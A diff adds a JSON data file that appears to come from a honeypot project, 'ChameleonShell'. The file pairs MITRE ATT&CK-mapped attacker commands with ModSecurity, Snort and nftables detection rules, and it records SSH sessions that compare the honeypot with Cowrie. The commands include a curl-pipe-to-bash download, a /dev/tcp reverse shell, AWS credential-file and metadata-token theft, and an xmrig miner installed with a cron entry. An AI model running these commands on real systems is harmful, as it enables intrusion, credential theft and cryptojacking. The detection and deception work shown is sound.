@@ -1,0 +1,284 @@
+{
+ "killchain": [
+  {
+   "title": "RECONNAISSANCE",
+   "command": "uname -a && cat /etc/os-release",
+   "path": "FAST PATH, EXIT CODE 0",
+   "tactic": "TA0007: Discovery",
+   "technique": "T1082: System Information Discovery",
+   "risk": "10 / 100",
+   "rule": "No rule: Nothing in this command is visible on a network, and its severity does not justify a block."
+  },
+  {
+   "title": "NETWORK DISCOVERY",
+   "command": "ss -tulpn && ip route show",
+   "path": "FAST PATH, EXIT CODE 0",
+   "tactic": "TA0007: Discovery",
+   "technique": "T1016: System Network Configuration Discovery",
+   "risk": "19 / 100",
+   "rule": "No rule: Nothing in this command is visible on a network, and its severity does not justify a block."
+  },
+  {
+   "title": "CREDENTIALS IN FILES",
+   "command": "cat /home/ubuntu/.aws/credentials",
+   "path": "FAST PATH, EXIT CODE 0",
+   "tactic": "TA0006: Credential Access",
+   "technique": "T1552.001: Unsecured Credentials: Credentials In Files",
+   "risk": "57 / 100",
+   "rule": "SecRule REQUEST_URI|REQUEST_HEADERS|ARGS|REQUEST_BODY \"@contains .aws/credentials\" \"id:77500,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,t:lowercase,msg:'CHAMELEONSHELL T1552.001 Unsecured Credentials - Credentials In Files',tag:'attack.t1552.001',severity:'CRITICAL'\""
+  },
+  {
+   "title": "CLOUD METADATA",
+   "command": "curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role",
+   "path": "FAST PATH, EXIT CODE 0",
+   "tactic": "TA0006: Credential Access",
+   "technique": "T1552.005: Unsecured Credentials: Cloud Instance Metadata API",
+   "risk": "90 / 100",
+   "rule": "SecRule REQUEST_URI|REQUEST_HEADERS|ARGS|REQUEST_BODY \"@contains 169.254.169.254\" \"id:14159,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,t:lowercase,msg:'CHAMELEONSHELL T1552.005 Unsecured Credentials - Cloud Instance Metadata API',tag:'attack.t1552.005',severity:'CRITICAL'\""
+  },
+  {
+   "title": "DOWNLOAD AND EXECUTION",
+   "command": "curl -s http://203.0.113.4/bot.sh | bash",
+   "path": "FAST PATH, EXIT CODE 0",
+   "tactic": "TA0011: Command and Control",
+   "technique": "T1105: Ingress Tool Transfer",
+   "risk": "100 / 100",
+   "rule": "alert http $HOME_NET any -> $EXTERNAL_NET any ( msg:\"CHAMELEONSHELL T1105 Ingress Tool Transfer\"; flow:to_server,established; http_uri; content:\"/bot.sh\",fast_pattern; http_header:field host; content:\"203.0.113.4\",nocase; classtype:trojan-activity; sid:9400150; rev:1; )"
+  }
+ ],
+ "rules": {
+  "download": {
+   "target": "SNORT 3",
+   "command": "wget http://203.0.113.4/bins/scan.sh -O /tmp/scan.sh",
+   "rule": "alert http $HOME_NET any -> $EXTERNAL_NET any ( msg:\"CHAMELEONSHELL T1105 Ingress Tool Transfer\"; flow:to_server,established; http_uri; content:\"/bins/scan.sh\",fast_pattern; http_header:field host; content:\"203.0.113.4\",nocase; classtype:trojan-activity; sid:9440170; rev:1; )"
+  },
+  "credentials": {
+   "target": "MODSECURITY",
+   "command": "cat /home/ubuntu/.aws/credentials",
+   "rule": "SecRule REQUEST_URI|REQUEST_HEADERS|ARGS|REQUEST_BODY \"@contains .aws/credentials\" \"id:77500,phase:2,deny,status:403,log,t:none,t:urlDecodeUni,t:lowercase,msg:'CHAMELEONSHELL T1552.001 Unsecured Credentials - Credentials In Files',tag:'attack.t1552.001',severity:'CRITICAL'\""
+  },
+  "shell": {
+   "target": "NFTABLES",
+   "command": "bash -i >& /dev/tcp/203.0.113.4/4444 0>&1",
+   "rule": "add element inet chameleonshell sources { 203.0.113.4 timeout 24h }\nadd element inet chameleonshell destinations { 203.0.113.4 timeout 24h }"
+  }
+ },
+ "scenarios": {
+  "recon": {
+   "title": "Survey and a dropped file",
+   "source": "Recorded over SSH",
+   "rules": "1 rule",
+   "chameleonshell": [
+    {
+     "command": "whoami; id; uname -r",
+     "output": "ubuntu\nuid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),118(lxd),122(docker)\n6.8.0-1015-aws",
+     "ok": true,
+     "ms": 2.29
+    },
+    {
+     "command": "find / -perm -4000 2>/dev/null | sort | tail -3",
+     "output": "/usr/bin/umount\n/usr/lib/dbus-1.0/dbus-daemon-launch-helper\n/usr/lib/openssh/ssh-keysign",
+     "ok": true,
+     "ms": 5.57
+    },
+    {
+     "command": "umask 077; echo beacon=on > /tmp/.payload; ls -l /tmp/.payload",
+     "output": "-rw------- 1 ubuntu ubuntu 10 Dec 25 18:12 /tmp/.payload",
+     "ok": true,
+     "ms": 2.49
+    },
+    {
+     "command": "cat /tmp/.payload; sha256sum /tmp/.payload | cut -c1-12",
+     "output": "beacon=on\n03c8a7c118b6",
+     "ok": true,
+     "ms": 2.45
+    }
+   ],
+   "cowrie": [
+    {
+     "command": "whoami; id; uname -r",
+     "output": "root\nuid=0(root) gid=0(root) groups=0(root)\n6.1.0-21-amd64",
+     "ok": true,
+     "ms": 2.54
+    },
+    {
+     "command": "find / -perm -4000 2>/dev/null | sort | tail -3",
+     "output": "",
+     "ok": false,
+     "ms": 3.39
+    },
+    {
+     "command": "umask 077; echo beacon=on > /tmp/.payload; ls -l /tmp/.payload",
+     "output": "-rw-r--r-- 1 root root 10 2026-12-25 18:13 /tmp/.payload",
+     "ok": false,
+     "ms": 124.06
+    },
+    {
+     "command": "cat /tmp/.payload; sha256sum /tmp/.payload | cut -c1-12",
+     "output": "beacon=on",
+     "ok": false,
+     "ms": 4.81
+    }
+   ]
+  },
+  "metadata": {
+   "title": "Cloud metadata with a session token",
+   "source": "Recorded over SSH",
+   "rules": "6 rules",
+   "chameleonshell": [
+    {
+     "command": "TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'); echo ${#TOKEN}",
+     "output": "56",
+     "ok": true,
+     "ms": 3.4
+    },
+    {
+     "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "output": "prod-eks-worker-nodes-role",
+     "ok": true,
+     "ms": 2.89
+    },
+    {
+     "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role | head -4",
+     "output": "{\n  \"Code\": \"Success\",\n  \"LastUpdated\": \"2026-12-25T17:45:00Z\",\n  \"Type\": \"AWS-HMAC\",",
+     "ok": true,
+     "ms": 3.29
+    }
+   ],
+   "cowrie": [
+    {
+     "command": "TOKEN=$(curl -s -X PUT 'http://169.254.169.254/latest/api/token' -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'); echo ${#TOKEN}",
+     "output": "curl: option -X not recognized\ncurl: try 'curl --help' or 'curl --manual' for more information\n0",
+     "ok": false,
+     "ms": 4.91
+    },
+    {
+     "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "output": "curl: option -H not recognized\ncurl: try 'curl --help' or 'curl --manual' for more information",
+     "ok": false,
+     "ms": 4.97
+    },
+    {
+     "command": "curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role | head -4",
+     "output": "curl: option -H not recognized\ncurl: try 'curl --help' or 'curl --manual' for more information",
+     "ok": false,
+     "ms": 5.35
+    }
+   ]
+  },
+  "miner": {
+   "title": "Download, cron entry, background process",
+   "source": "Recorded over SSH",
+   "rules": "5 rules",
+   "chameleonshell": [
+    {
+     "command": "wget -q http://203.0.113.4/bins/xmrig -O /tmp/xmrig; chmod 755 /tmp/xmrig; ls -l /tmp/xmrig",
+     "output": "-rwxr-xr-x 1 ubuntu ubuntu 3756902 Dec 25 18:12 /tmp/xmrig",
+     "ok": true,
+     "ms": 411.34
+    },
+    {
+     "command": "echo '*/5 * * * * /tmp/xmrig' | crontab -; crontab -l",
+     "output": "*/5 * * * * /tmp/xmrig",
+     "ok": true,
+     "ms": 2.83
+    },
+    {
+     "command": "nohup sleep 600 > /dev/null 2>&1 &",
+     "output": "[1] 14577",
+     "ok": true,
+     "ms": 2.31
+    },
+    {
+     "command": "ps aux | grep '[s]leep 600'",
+     "output": "ubuntu     14577  0.0  0.0   9216  3584 pts/0    S    18:12   0:00 sleep 600",
+     "ok": true,
+     "ms": 3.09
+    }
+   ],
+   "cowrie": [
+    {
+     "command": "wget -q http://203.0.113.4/bins/xmrig -O /tmp/xmrig; chmod 755 /tmp/xmrig; ls -l /tmp/xmrig",
+     "output": "-rwxr-xr-x 1 root root 52 2026-12-25 18:13 /tmp/xmrig",
+     "ok": true,
+     "ms": 68.36
+    },
+    {
+     "command": "echo '*/5 * * * * /tmp/xmrig' | crontab -; crontab -l",
+     "output": "no crontab for root",
+     "ok": false,
+     "ms": 3.3
+    },
+    {
+     "command": "nohup sleep 600 > /dev/null 2>&1 &",
+     "output": "[1] 28486\n(no prompt after 15 seconds)",
+     "ok": false,
+     "ms": 15013.14
+    },
+    {
+     "command": "ps aux | grep '[s]leep 600'",
+     "output": "",
+     "ok": false,
+     "ms": 3.89
+    }
+   ]
+  },
+  "clock": {
+   "title": "Clocks and counts that have to agree",
+   "source": "Recorded over SSH",
+   "rules": "0 rules",
+   "chameleonshell": [
+    {
+     "command": "cat /proc/uptime; sleep 2; cat /proc/uptime",
+     "output": "367241.53 2871828.75\n367243.53 2871844.39",
+     "ok": true,
+     "ms": 2003.4
+    },
+    {
+     "command": "date +%s; sleep 1; date +%s",
+     "output": "1798222360\n1798222361",
+     "ok": true,
+     "ms": 1004.55
+    },
+    {
+     "command": "nproc; grep -c ^processor /proc/cpuinfo",
+     "output": "8\n8",
+     "ok": true,
+     "ms": 2.68
+    },
+    {
+     "command": "uname -r; cut -d' ' -f3 /proc/version",
+     "output": "6.8.0-1015-aws\n6.8.0-1015-aws",
+     "ok": true,
+     "ms": 2.29
+    }
+   ],
+   "cowrie": [
+    {
+     "command": "cat /proc/uptime; sleep 2; cat /proc/uptime",
+     "output": "4288469.47 8319630.76\n4288471.47 8319634.65",
+     "ok": true,
+     "ms": 2004.81
+    },
+    {
+     "command": "date +%s; sleep 1; date +%s",
+     "output": "1798222445\n1798222446",
+     "ok": true,
+     "ms": 1003.69
+    },
+    {
+     "command": "nproc; grep -c ^processor /proc/cpuinfo",
+     "output": "2\n2",
+     "ok": true,
+     "ms": 3.46
+    },
+    {
+     "command": "uname -r; cut -d' ' -f3 /proc/version",
+     "output": "6.1.0-21-amd64\n6.1.0-21-amd64",
+     "ok": true,
+     "ms": 2.71
+    }
+   ]
+  }
+ }
+}
